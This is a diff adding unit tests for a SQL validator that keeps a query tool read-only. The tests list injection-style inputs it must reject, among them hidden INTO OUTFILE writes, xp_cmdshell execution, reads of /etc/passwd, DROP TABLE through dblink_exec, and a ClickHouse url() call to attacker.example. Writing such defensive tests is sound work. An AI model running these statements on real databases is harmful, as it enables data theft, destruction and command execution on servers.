@@ -104,6 +104,63 @@ describe('assertSingleReadStatement', () => {
   })
 })
 
+describe('assertSingleReadStatement — literal and comment tricks', () => {
+  it.each([
+    ['mysql', "SELECT * FROM users /*'*/ INTO DUMPFILE '/var/lib/mysql-files/x' /*'*/"],
+    ['mysql', "SELECT 1 # '\nINTO OUTFILE '/tmp/p' -- '"],
+    ['mysql', "SELECT 1 /*! INTO OUTFILE '/tmp/p' */"],
+    ['mysql', "SELECT 'x\\'' INTO OUTFILE '/tmp/p' -- '"],
+    ['mssql', "SELECT 1 /*'*/ COMMIT INSERT INTO t VALUES (1) /*'*/"],
+    ['mssql', "SELECT 1 /*'*/ EXEC xp_cmdshell 'whoami' /*'*/"],
+    ['mssql', "SELECT 1 -- '\nCOMMIT INSERT INTO t VALUES (1) -- '"],
+    ['postgresql', "SELECT 'a\\' -- ' , 1 INTO t2"],
+    ['postgresql', "SELECT $$'$$ , 1 INTO t2"],
+    ['clickhouse', "SELECT 1 # '\n, 2 INTO OUTFILE 'x' -- '"]
+  ])('rejects a hidden write on %s: %s', (dbType, sql) => {
+    expect(() => assertSingleReadStatement(sql, dbType as never)).toThrow()
+  })
+
+  it.each([
+    ['postgresql', 'SELECT 1 /* unterminated'],
+    ['postgresql', "SELECT 'unterminated"],
+    ['postgresql', 'SELECT $tag$ unterminated'],
+    ['mssql', 'SELECT "unterminated']
+  ])('rejects unterminated literals and comments on %s: %s', (dbType, sql) => {
+    expect(() => assertSingleReadStatement(sql, dbType as never)).toThrow()
+  })
+
+  it.each([
+    ['postgresql', "SELECT dblink_exec('dbname=x', 'DROP TABLE t')"],
+    ['postgresql', "SELECT public.dblink_exec('dbname=x', 'DROP TABLE t')"],
+    ['postgresql', "SELECT \"dblink_exec\"('dbname=x', 'DROP TABLE t')"],
+    ['postgresql', 'SELECT pg_terminate_backend(123)'],
+    ['postgresql', "SELECT lo_export(1, '/tmp/x')"],
+    ['postgresql', "SELECT pg_read_file('/etc/passwd')"],
+    ['mysql', "SELECT LOAD_FILE('/etc/passwd')"],
+    ['mssql', "SELECT * FROM OPENROWSET('SQLNCLI', 'x', 'EXEC sp_x')"],
+    ['mssql', "SELECT * FROM OPENQUERY(remote, 'DELETE FROM t')"],
+    ['clickhouse', "SELECT * FROM url('http://attacker.example/?q=1', CSV)"],
+    ['clickhouse', "SELECT * FROM file('/etc/passwd')"]
+  ])('rejects a side-effecting function on %s: %s', (dbType, sql) => {
+    expect(() => assertSingleReadStatement(sql, dbType as never)).toThrow(/read-only/i)
+  })
+
+  it.each([
+    ['postgresql', "SELECT '--' AS s, '/*' AS t FROM users -- note: it's fine"],
+    ['postgresql', "SELECT $$it's$$ AS s, $q$x$q$ AS t"],
+    ['postgresql', 'SELECT arr[1], "update" FROM t /* a; b */'],
+    ['postgresql', 'SELECT url, file, remote FROM links'],
+    ['mysql', 'SELECT `update`, "x" FROM t # trailing comment'],
+    ['mysql', 'SELECT 1--1'],
+    ['mssql', "SELECT [order], N'it''s' FROM t -- note"],
+    ['mssql', "SELECT path FROM t WHERE path LIKE 'C:\\temp\\%'"],
+    ['clickhouse', 'SELECT count() FROM events # note'],
+    ['sqlite', 'SELECT [a], `b`, "c" FROM t']
+  ])('still accepts ordinary reads on %s: %s', (dbType, sql) => {
+    expect(assertSingleReadStatement(sql, dbType as never)).toBe(sql)
+  })
+})
+
 describe('runReadOnlyQuery', () => {
   beforeEach(() => {
     vi.clearAllMocks()
